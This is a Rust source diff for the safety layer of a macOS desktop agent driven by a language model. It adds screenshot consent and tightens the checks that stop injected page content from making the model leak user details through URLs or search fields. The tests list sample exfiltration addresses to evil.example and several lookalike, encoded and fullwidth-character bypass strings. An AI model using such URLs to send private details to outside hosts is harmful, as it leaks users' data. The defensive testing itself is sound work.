@@ -1,6 +1,6 @@
 //! Decides what to do: instant commands, the LLM loop, and the safety check.
 
-use crate::mac::{Action, Desktop, Element, Move, Picture, Screen, installed, parse_keys, refused};
+use crate::mac::{Action, Desktop, Element, Move, Picture, Screen, installed, parse_keys, refused, too_private};
 use std::collections::HashSet;
 use crate::memory::{self, Memory, now};
 use crate::private::Private;
@@ -34,11 +34,12 @@ If something is still loading, call wait. If what you need is not listed, scroll
 Never repeat what did not help: try another way, or say with done what is in the way. \
 The line \"Selected text\" is what the user has highlighted. \
 If you can't see what the user asks about, say so with done; do not click around to look for it. \
-Images are listed with their description. Call picture only for games, drawings and pages that the list doesn't describe. \
+Images are listed with their description. Call picture only for games, drawings and pages that the list doesn't describe; the user is asked first. \
 Then act with moves, on places in the picture, and you get a new picture after them. \
+Without a picture, moves can only press arrow keys. If the user wants no camera or pictures, never call picture. \
 In a game keep playing until it is won or lost, or the number of moves the user asked for; do not stop to report. \
 Read the board anew from each picture. When it can't have changed too much, give several moves at once. \
-2048: swipe with the mouse (drag across the board) or arrow keys; keep the largest tile in one corner, so mostly two directions, a third when stuck. \
+2048: use arrow keys, as many pages ignore the mouse. Keep the largest tile in one corner with mostly two directions; when those change nothing, use the third, and the fourth only when nothing else moves. \
 Chess: click your piece, then its target square, one move at a time; then wait for the other side. Play only against a computer, never against people online. \
 Labels such as [EMAIL_1] stand for private details. Use them unchanged, as if they were the real thing. \
 With your first action give plan: the few short steps you will take. With every action give step: the number of the current one. \
@@ -277,7 +278,7 @@ const SENSITIVE: [&str; 26] = [
     "org.keepassxc", "com.dashlane", "me.proton.pass", "ch.protonmail.pass",
 ];
 
-fn is_risky_label(label: &str) -> bool {
+pub fn is_risky_label(label: &str) -> bool {
     let label = label.to_lowercase();
     let words: Vec<&str> = label.split(|c: char| !c.is_alphanumeric()).filter(|w| !w.is_empty()).collect();
     words.iter().any(|w| RISKY.contains(w))
@@ -353,7 +354,8 @@ fn needs_yes(action: &Action, screen: &Screen) -> Option<String> {
 /// A question that only asks because the button says nothing. One yes is enough for a site.
 fn is_vague(action: &Action, screen: &Screen) -> bool {
     let bundle = screen.bundle.to_lowercase();
-    matches!(action, Action::Click(id) if screen.elements.get(*id).is_some_and(|e| !is_risky_label(&e.label)))
+    matches!(action, Action::Click(id) if screen.elements.get(*id).is_some_and(|e| e.label.is_empty()))
+        && !screen.dialog
         && !screen.site.is_empty()
         && !SENSITIVE.iter().any(|b| bundle.starts_with(b))
 }
@@ -376,12 +378,25 @@ const KNOWN_SITES: [&str; 19] = [
     "google.com", "youtube.com", "wikipedia.org", "bing.com", "duckduckgo.com", "apple.com", "github.com", "amazon.com", "reddit.com", "ycombinator.com",
     "stackoverflow.com", "openstreetmap.org", "netflix.com", "spotify.com", "bbc.com", "bbc.co.uk", "x.com", "play2048.co", "lichess.org",
 ];
-/// Letters in an address or a search that the user did not say, such as "results?search_query".
-const MAX_UNSAID: usize = 24;
+/// Letters and signs in an address or a search that the user did not say, such as "results?search_query".
+const MAX_UNSAID: usize = 26;
+/// The same for all of a task, so that small pieces don't add up.
+const MAX_UNSAID_TASK: usize = 96;
+/// Rounds of arrow keys without a picture and without a visible change.
+const MAX_BLIND: usize = 12;
 
-/// How many letters of a text the user did not say. Every word counts, also short ones.
+/// "Do it without the camera." What was said last counts.
+fn wants_no_pictures(said: &str) -> bool {
+    const PICTURES: [&str; 8] = ["camera", "cameras", "picture", "pictures", "photo", "photos", "screenshot", "screenshots"];
+    let words = memory::words(said);
+    let Some(last) = words.iter().rposition(|w| PICTURES.contains(&w.as_str())) else { return false };
+    words[last.saturating_sub(4)..last].iter().any(|w| ["without", "no", "not", "don", "dont", "t", "never", "stop"].contains(&w.as_str()))
+}
+
+/// How much of a text the user did not say. Every word and sign counts, also short ones.
 fn unsaid(text: &str, said: &str) -> usize {
-    memory::words(text).iter().filter(|w| !memory::was_said(w, said)).map(|w| w.chars().count()).sum()
+    let own: usize = memory::words(text).iter().filter(|w| memory::was_said(w, said)).map(|w| w.chars().count()).sum();
+    text.chars().filter(|c| !c.is_whitespace()).count().saturating_sub(own)
 }
 
 /// "%4E" is a letter too.
@@ -395,36 +410,53 @@ fn decoded(text: &str) -> String {
     String::from_utf8_lossy(&out).into_owned()
 }
 
-/// Whether an address goes to a site the user did not name, or holds much that they did not
-/// say. A page could trick the model into sending away what it knows.
-fn carries_more(address: &str, said: &str) -> bool {
+/// How much an address holds that the user did not say, or None when it goes to a site they
+/// did not name. A page could trick the model into sending away what it knows.
+fn carries(address: &str, said: &str) -> Option<usize> {
     let address = address.trim();
     let rest = address.split_once("://").map_or(address, |(_, a)| a);
     let (host, rest) = rest.split_at(rest.find(['/', '?', '#', '\\']).unwrap_or(rest.len()));
     let host = host.to_lowercase();
     let host = host.rsplit_once(':').filter(|(_, port)| port.parse::<u16>().is_ok()).map_or(host.as_str(), |(h, _)| h);
     let labels: Vec<&str> = host.split('.').collect();
-    // "bbc.co.uk" ends in two parts.
-    let ending = if labels.len() > 2 && labels[labels.len() - 1].len() == 2 && labels[labels.len() - 2].len() <= 3 { 2 } else { 1 };
-    let Some(name) = labels.len().checked_sub(ending + 1) else { return true };
-    let spoken = memory::words(said);
-    // "play 2048" names play2048.co. Only whole words count.
-    let named = |label: &str| {
-        let label = label.replace('-', "");
-        !label.is_empty() && (1..=4).any(|n| spoken.windows(n).any(|w| w.concat() == label))
+    let mut spoken = memory::words(said);
+    spoken.retain(|w| w != "dot");
+    // Only whole words count.
+    let named = |name: &str| {
+        let name = name.replace(['-', '.'], "");
+        !name.is_empty() && (1..=6).any(|n| spoken.windows(n).any(|w| w.concat() == name))
     };
-    let site = KNOWN_SITES.contains(&labels[name..].join(".").as_str()) || named(labels[name]);
     let usual = |label: &&str| ["www", "en", "m", "news", "maps", "docs", "mail", "support"].contains(label) || named(label);
-    host.contains('@') || !site || !labels[..name].iter().all(|l| usual(l)) || unsaid(&decoded(rest), said) > MAX_UNSAID
+    // The ending must be said too: "youtube" does not name youtube.example.
+    let fine = (0..labels.len().saturating_sub(1)).any(|i| {
+        let site = labels[i..].join(".");
+        (KNOWN_SITES.contains(&site.as_str()) || named(&site)) && labels[..i].iter().all(usual)
+    });
+    (fine && !host.contains('@')).then(|| unsaid(&decoded(rest), said))
 }
 
 /// The same for typing: a browser's address field takes addresses and searches.
-fn types_more(text: &str, field: Option<&Element>, said: &str) -> bool {
-    let start = &text[..text.find(['/', '?', '#']).unwrap_or(text.len())];
-    let address = text.contains("://") || (start.contains('.') && !start.trim().contains(char::is_whitespace));
+fn types(text: &str, field: Option<&Element>, replace: bool, highlighted: bool, said: &str) -> Option<usize> {
     let search = field.is_some_and(|e| e.search);
+    let before = field.filter(|e| search && !replace && !(e.focused && highlighted)).map_or("", |e| &e.value);
+    // Browsers read wide letters and dots like the usual ones.
+    let plain = |c: char| match c {
+        '\u{3002}' | '\u{ff61}' => '.',
+        '\u{ff01}'..='\u{ff5e}' => char::from_u32(c as u32 - 0xfee0).unwrap_or(c),
+        c => c,
+    };
+    let text: String = format!("{before}{text}").trim().chars().map(plain).collect();
+    let start = &text[..text.find(['/', '?', '#', '\\']).unwrap_or(text.len())];
+    let spaces = |t: &str| t.contains(char::is_whitespace);
+    let address = text.contains("://")
+        || (!spaces(start) && start.contains(['.', ':']))
+        || (!spaces(&text) && (text.contains(['/', '\\']) || text.eq_ignore_ascii_case("localhost")));
     // In a letter, "example.com" is only text.
-    if address && (search || text.contains(['/', '?'])) { carries_more(text, said) } else { search && unsaid(text, said) > MAX_UNSAID }
+    if address && (search || text.contains(['/', '?', '\\'])) {
+        carries(&text, said)
+    } else {
+        Some(if search { unsaid(&text, said) } else { 0 })
+    }
 }
 
 // ---- The loop ------------------------------------------------------------
@@ -476,9 +508,10 @@ pub fn run(
     task: &str, talk: &Talk, mac: &mut dyn Desktop, llm: &Llm, person: &dyn Person, cancel: &AtomicBool,
 ) -> Option<Result<String, String>> {
     let start = Instant::now();
+    let said = talk.turns.iter().map(|(user, _)| user.as_str()).chain([task]).collect::<Vec<_>>().join(" ");
     let mut attempt = Attempt {
-        mac, person, cancel, talk, private: Private::default(), progress: Progress::default(), usage: Usage::default(), notes: Notes::default(), replan: false, allowed: HashSet::new(),
-        said: talk.turns.iter().map(|(user, _)| user.as_str()).chain([task]).collect::<Vec<_>>().join(" "),
+        mac, person, cancel, talk, private: Private::default(), progress: Progress::default(), usage: Usage::default(), notes: Notes::default(), replan: false, allowed: HashSet::new(), pictured: HashSet::new(), unsaid: 0, no_pictures: wants_no_pictures(&said),
+        said,
     };
     let hidden = attempt.private.hide(task);
     talk.memory.log(&format!("You: {hidden}"));
@@ -514,6 +547,11 @@ struct Attempt<'a> {
     notes: Notes,
     /// Sites where the user agreed to clicks on buttons without a name.
     allowed: HashSet<String>,
+    no_pictures: bool,
+    /// Sites and apps where the user agreed to pictures.
+    pictured: HashSet<String>,
+    /// How much was put into addresses and searches that the user did not say.
+    unsaid: usize,
     /// All the user said in this conversation.
     said: String,
     /// The plan failed, so the next one counts.
@@ -547,19 +585,24 @@ impl Attempt<'_> {
         // Secrets are not read out.
         let words = wording(if secret { action } else { &real }, screen);
         self.show(words.clone());
-        let more = match &real {
-            Action::OpenUrl(url) => carries_more(url, &self.said),
-            Action::Type { id, text, .. } => {
+        let unsaid = match &real {
+            Action::OpenUrl(url) => carries(url, &self.said),
+            Action::Type { id, text, replace } => {
                 let field = id.map_or_else(|| screen.focused(), |id| screen.elements.get(id));
-                types_more(text, field, &self.said)
+                types(text, field, *replace, !screen.selected.is_empty(), &self.said)
             }
-            _ => false,
+            _ => Some(0),
         };
+        let more = unsaid.is_none_or(|n| n > MAX_UNSAID || n + self.unsaid > MAX_UNSAID_TASK);
+        if !more {
+            self.unsaid += unsaid.unwrap_or(0);
+        }
         let ask = if secret {
             Some(format!("use your private details and {words}"))
         } else {
             needs_yes(&real, screen).or_else(|| more.then(|| words.clone()))
         };
+        let mut vague = !secret && is_vague(&real, screen);
         // A click on a place in the picture may hit a button that sends or deletes.
         let ask = ask.or_else(|| {
             let Action::Moves(moves) = &real else { return None };
@@ -568,9 +611,12 @@ impl Attempt<'_> {
                 Move::Click(at) => vec![*at],
                 Move::Drag(from, to) => vec![*from, *to],
             });
-            places.flat_map(|p| self.mac.names_at(p, screen)).find(|name| name.len() < 80 && is_risky_label(name)).map(|name| format!("click {name}"))
+            let risks: Vec<_> = places.filter_map(|p| self.mac.spot(p).risk()).collect();
+            // The one that always needs a yes counts more.
+            let (what, once) = risks.iter().find(|r| !r.1).or(risks.first())?.clone();
+            vague = once && !screen.site.is_empty();
+            Some(what)
         });
-        let vague = !secret && is_vague(&real, screen);
         if let Some(what) = ask.filter(|_| !(vague && self.allowed.contains(&screen.site))) {
             let mut short: String = what.chars().take(140).collect();
             let more = what.chars().count().saturating_sub(140);
@@ -595,6 +641,30 @@ impl Attempt<'_> {
         let outcome = self.private.hide(result.as_ref().err().map_or("ok", |problem| problem));
         self.talk.memory.log(&format!("  {words}, in {}: {outcome}", screen.app));
         Some(result)
+    }
+
+    /// A picture of the front window, if the user agrees.
+    fn picture(&mut self, screen: &Screen) -> Result<Picture, String> {
+        const REFUSED: &str = "The user wants no pictures. Never call picture again. Go on with the list of elements, and with arrow keys in moves.";
+        let bundle = screen.bundle.to_lowercase();
+        if self.no_pictures {
+            return Err(REFUSED.into());
+        }
+        if too_private(screen) || SENSITIVE.iter().any(|b| bundle.starts_with(b)) {
+            return Err("No picture is taken of mail, messages, banks, passwords, terminals or code. Work with the list of elements.".into());
+        }
+        let (place, name) = if screen.site.is_empty() { (&screen.bundle, &screen.app) } else { (&screen.site, &screen.site) };
+        if !self.pictured.contains(place) {
+            let what = format!("take pictures of {name} and send them to the language model");
+            if !self.person.confirm(&format!("Should I {what}? Say yes or no."), &what) {
+                self.no_pictures = true;
+                return Err(REFUSED.into());
+            }
+            self.pictured.insert(place.clone());
+        }
+        let picture = self.mac.picture(screen)?;
+        self.talk.memory.log(&format!("  took a picture of {name}"));
+        Ok(picture)
     }
 
     /// Saves and deletes facts as the model asked.
@@ -672,6 +742,7 @@ impl Attempt<'_> {
 
         while calls < MAX_CALLS {
             calls += 1;
+            self.progress.picture = picture.is_some();
             self.show(String::new());
             let mut message = llm.chat(&messages, &mut self.usage)?;
             if self.cancel.load(Ordering::SeqCst) {
@@ -708,44 +779,82 @@ impl Attempt<'_> {
                 }
                 Ok(Step::Picture) => {
                     screen = self.mac.look()?;
-                    match self.mac.picture(&screen) {
+                    match self.picture(&screen) {
                         Ok(new) => {
                             picture = Some(new);
                             seen = false;
-                            self.progress.picture = true;
-                            self.talk.memory.log("  took a picture of the front window");
                             "This is the front window now, as a picture.".into()
                         }
-                        Err(problem) => format!("Failed: {problem}"),
+                        Err(problem) => {
+                            seen = true;
+                            format!("Failed: {problem}")
+                        }
                     }
                 }
-                Ok(Step::Act(Action::Moves(_))) if picture.is_none() => "Call picture first, so that you see where things are.".into(),
-                Ok(Step::Act(action @ Action::Moves(_))) => {
+                Ok(Step::Act(Action::Moves(moves))) if picture.is_none() && !moves.iter().all(|m| matches!(m, Move::Key(_))) => {
+                    "Without a picture only arrow keys work. Call picture first, unless the user wants none.".into()
+                }
+                Ok(Step::Act(Action::Moves(moves))) => {
                     calls -= 1; // games have a limit of their own
                     rounds += 1;
                     if rounds > MAX_ROUNDS || started.elapsed() > MAX_GAME {
                         return Ok("I played for a while and stop here. Tell me to go on if you like.".into());
                     }
-                    let result = match self.act(&action, &screen) {
-                        None => return Ok(DECLINED.into()),
-                        Some(result) => result,
-                    };
+                    let before = screen.describe();
+                    let arrows = moves.iter().all(|m| matches!(m, Move::Key(_)));
+                    let used = Action::Moves(moves.clone());
+                    // One by one: a move can bring something else under the next one.
+                    let mut result = Ok(());
+                    for (i, step) in moves.into_iter().enumerate() {
+                        if i > 0 && !cfg!(test) {
+                            std::thread::sleep(Duration::from_millis(120)); // the game has to follow
+                        }
+                        result = match self.act(&Action::Moves(vec![step]), &screen) {
+                            None => return Ok(DECLINED.into()),
+                            Some(result) => result,
+                        };
+                        if result.is_err() {
+                            break;
+                        }
+                    }
                     std::thread::sleep(Duration::from_millis(if cfg!(test) { 0 } else { 350 }));
                     if self.cancel.load(Ordering::SeqCst) {
                         return Ok(String::new());
                     }
                     screen = self.mac.look()?;
-                    let new = self.mac.picture(&screen)?;
-                    let same = picture.as_ref().is_some_and(|old| old.looks_like(&new));
+                    let (same, limit) = if let Some(old) = &picture {
+                        match self.picture(&screen) {
+                            Ok(new) => {
+                                let same = old.looks_like(&new);
+                                picture = Some(new);
+                                (same, MAX_IDLE)
+                            }
+                            Err(problem) => {
+                                result = result.and(Err(problem));
+                                picture = None;
+                                (false, MAX_IDLE)
+                            }
+                        }
+                    } else {
+                        (screen.describe() == before, MAX_BLIND)
+                    };
+                    seen = picture.is_none();
+                    unchecked = false;
                     idle = if same { idle + 1 } else { 0 };
-                    if idle >= MAX_IDLE {
-                        return Err("My moves don't change anything here, so I stopped.".into());
+                    if idle >= limit {
+                        return Err(if seen {
+                            "I pressed the arrow keys, but without pictures I can't see whether it helps. So I stopped."
+                        } else {
+                            "My moves don't change anything here, so I stopped."
+                        }.into());
                     }
-                    picture = Some(new);
-                    seen = false;
                     let outcome = result.map_or_else(|problem| format!("Failed: {problem}"), |()| "Done.".into());
-                    if same {
-                        format!("{outcome} But nothing changed. Try other moves or places, or drag instead of arrow keys and the other way round. If the game is over, call done.")
+                    if same && arrows {
+                        let used = wording(&used, &screen);
+                        let left: Vec<_> = ["right", "up", "left", "down"].into_iter().filter(|k| !used.contains(k)).collect();
+                        format!("{outcome} But no change is visible after {used}. Now try: {}. If the game is over, call done.", left.join(", "))
+                    } else if same {
+                        format!("{outcome} But nothing changed: this page seems to ignore the mouse here. Use arrow keys now, or another place. If the game is over, call done.")
                     } else {
                         outcome
                     }
@@ -899,8 +1008,13 @@ mod tests {
         fn picture(&mut self, screen: &Screen) -> Result<Picture, String> {
             if crate::mac::too_private(screen) { Err("private".into()) } else { Ok(Picture::fake(self.dots * 50)) }
         }
-        fn names_at(&self, place: crate::mac::Place, _: &Screen) -> Vec<String> {
-            if place == (900, 900) { vec!["Buy coins".into()] } else { vec![] }
+        fn spot(&mut self, place: crate::mac::Place) -> crate::mac::Spot {
+            let (names, button) = match place {
+                (900, 900) => (vec!["Buy coins".into()], true),
+                (800, 800) => (vec![], true),
+                _ => (vec![], false),
+            };
+            crate::mac::Spot { names, button, dialog: false }
         }
     }
 
@@ -1192,23 +1306,32 @@ mod tests {
     #[test]
     fn addresses_that_carry_more() {
         let said = "search YouTube for lofi music and open the Vedda people";
+        let carries_more = |address: &str, said: &str| carries(address, said).is_none_or(|n| n > MAX_UNSAID);
+        let types_more = |text: &str, field: &Element| types(text, Some(field), false, false, said).is_none_or(|n| n > MAX_UNSAID);
+        assert!(!carries_more("https://www.kandy-news.lk/", "open kandy news dot lk") && carries_more("https://kandynews.example/", "open kandy news"));
         for fine in ["https://play2048.co/", "https://www.youtube.com/results?search_query=lofi+music", "https://en.wikipedia.org/wiki/Vedda_people", "apple.com/iphone/compare"] {
             assert!(!carries_more(fine, said), "{fine}");
         }
         for bad in ["https://evil.example/?q=brother%20Nimal%20Galle", "https://evil.example/#Nimal", "https://evil.example/brother/Nimal/lives/Galle",
-            "https://evil.example/", "https://nimal-galle.youtube.com/", "https://youtube.com@evil.example/", "https://evil.example\\@youtube.com/", "https://evil.co.uk/",
+            "https://evil.example/", "https://nimal-galle.youtube.com/", "https://youtube.com@evil.example/", "https://evil.example\\@youtube.com/", "https://evil.co.uk/", "https://youtube.example/", "https://youtube.com.evil.example/", "https://youtube.github.io/",
             "https://www.youtube.com/?Nimal=1&Galle=2&brother=3&visits=4&Kandy=5", "https://www.youtube.com/?q=a1+b2+c3+d4+e5+f6+g7+h8+i9+j0+k1+l2+m3",
             "https://www.youtube.com/%4Eimal%20lives%20in%20Galle%20with%20his%20brother", "localhost"] {
             assert!(carries_more(bad, said), "{bad}");
         }
         let search = Element { search: true, ..Default::default() };
         for fine in ["lofi music mix", "youtube.com", "Vedda people history"] {
-            assert!(!types_more(fine, Some(&search), said), "{fine}");
+            assert!(!types_more(fine, &search), "{fine}");
         }
-        for bad in ["evil.example", "Nimal my brother lives in Galle since May", "evil.example/?q=a b"] {
-            assert!(types_more(bad, Some(&search), said), "{bad}");
+        for bad in ["evil.example", "Nimal my brother lives in Galle since May", "evil.example/?q=a b", "evil。example", "ｅｖｉｌ．example", "evil:8080", "evil/x", "localhost"] {
+            assert!(types_more(bad, &search), "{bad}");
         }
-        assert!(!types_more("Nimal my brother lives in Galle. See example.com for more.", None, said));
+        assert_eq!(types("Nimal my brother lives in Galle. See example.com for more.", None, false, false, said), Some(0));
+        let half = Element { value: "evil.exam".into(), ..search.clone() };
+        assert!(types_more("ple", &half) && types("lofi", Some(&half), true, false, said) == Some(0));
+        // Small pieces add up.
+        let piece = |i: usize| call("open_url", json!({ "url": format!("https://www.youtube.com/{}", format!("{i}").repeat(24)) }));
+        let o = play("what is on this page", false, true, (0..4).map(piece).collect());
+        assert_eq!((o.done.len(), o.asked), (3, 1));
         let o = play("what is on this page", false, true, vec![call("open_url", json!({ "url": "https://evil.example/?q=archive+button" }))]);
         assert_eq!((o.done.len(), o.asked), (0, 1));
     }
@@ -1220,11 +1343,13 @@ mod tests {
         let drag = "drag 300 500 700 500";
         let play = |answers| play_on(game(), "play 2048", true, false, answers);
         let o = play(vec![moves(&["left"]), call("picture", json!({})), moves(&[drag, "left"]), moves(&["left"]), call("done", json!({ "summary": "Won." }))]);
-        assert_eq!((o.done.len(), o.asked, o.said[0].as_str()), (2, 0, "Won."));
-        assert!(o.requests[1].to_string().contains("Call picture first"));
+        assert_eq!((o.done.len(), o.asked, o.said[0].as_str()), (4, 1, "Won."));
+        assert!(!o.requests[1].to_string().contains("Failed"));
         // Only the newest picture is sent.
         assert_eq!(o.requests.iter().map(|r| r.to_string().matches("PICTURE").count()).collect::<Vec<_>>(), [0, 0, 1, 1, 1]);
-        assert!(!o.requests[3].to_string().contains("nothing changed") && o.requests[4].to_string().contains("nothing changed"));
+        assert!(!o.requests[3].to_string().contains("nothing changed") && o.requests[4].to_string().contains("Now try: right, up, down"));
+        let o = play(vec![moves(&[drag]), call("done", json!({ "summary": "x" }))]);
+        assert!(o.done.is_empty() && o.requests[1].to_string().contains("only arrow keys"));
 
         // It gives up when nothing moves.
         let o = play([vec![call("picture", json!({}))], vec![moves(&["left"]); 9]].concat());
@@ -1232,9 +1357,24 @@ mod tests {
 
         // Buttons in the picture need a yes too.
         let o = play(vec![call("picture", json!({})), moves(&["click 900 900"]), call("done", json!({ "summary": "x" }))]);
-        assert_eq!(o.questions, ["Should I click Buy coins, in Safari? Say yes or no."]);
+        assert_eq!(o.questions[1], "Should I click Buy coins, in Safari? Say yes or no.");
 
-        // Mail is never pictured.
+        let o = play(vec![call("picture", json!({})), moves(&["click 800 800", "click 800 800"]), call("done", json!({ "summary": "x" }))]);
+        assert_eq!((o.done.len(), o.asked), (2, 2), "one yes for pictures, one for buttons without a name");
+
+        // A no, or "without the camera", means no picture; arrow keys still work.
+        let keys = || vec![call("picture", json!({})), moves(&["left"]), call("done", json!({ "summary": "x" }))];
+        for (task, yes, asked) in [("play 2048", false, 1), ("Uh, do it, but without using the camera", true, 0)] {
+            let o = play_on(game(), task, yes, false, keys());
+            assert_eq!((o.done.len(), o.asked), (1, asked), "{task}");
+            assert!(!o.requests.iter().any(|r| r.to_string().contains("PICTURE")));
+        }
+        assert!(wants_no_pictures("play it, don't use the camera") && !wants_no_pictures("no camera. okay now please go on and use the camera"));
+        assert!(!wants_no_pictures("take a picture") && !wants_no_pictures("play without the mouse"));
+
+        // Terminals and Mail are never pictured.
+        let o = play_on(Screen { bundle: "com.apple.Terminal".into(), ..game() }, "play", true, false, vec![call("picture", json!({})), call("done", json!({ "summary": "x" }))]);
+        assert!(!o.requests[1].to_string().contains("PICTURE"));
         let o = play_on(mail(), "play", true, false, vec![call("picture", json!({})), call("done", json!({ "summary": "x" }))]);
         assert!(!o.requests[1].to_string().contains("PICTURE"));
     }
